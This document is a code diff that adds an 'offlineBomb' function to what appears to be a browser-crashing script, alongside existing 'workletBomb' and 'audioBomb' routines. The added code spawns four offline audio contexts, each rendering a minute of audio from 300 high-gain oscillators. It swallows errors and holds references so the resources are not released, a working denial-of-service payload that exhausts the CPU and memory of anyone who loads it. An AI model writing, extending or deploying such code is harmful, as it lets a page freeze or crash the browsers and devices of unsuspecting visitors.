@@ -109,6 +109,32 @@
         };
 
         CC.try(workletBomb);
+
+        const offlineBomb = function () {
+            const OAC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+            if (!OAC) return;
+            for (let c = 0; c < 4; c++) {
+                CC.try(function () {
+                    const o = new OAC(2, 48000 * 60, 48000);
+                    for (let i = 0; i < 300; i++) {
+                        const osc = o.createOscillator();
+                        const gain = o.createGain();
+                        osc.type = ['sine', 'square', 'sawtooth', 'triangle'][i % 4];
+                        osc.frequency.value = 20 + Math.random() * 20000;
+                        gain.gain.value = 1000;
+                        osc.connect(gain);
+                        gain.connect(o.destination);
+                        try { osc.start(); } catch (e) {}
+                    }
+                    const p = o.startRendering();
+                    if (p && p.catch) p.catch(function () {});
+                    CC._offline = CC._offline || [];
+                    CC._offline.push(o);
+                });
+            }
+        };
+
+        CC.try(offlineBomb);
     }
 
     CC.audioBomb = function () {
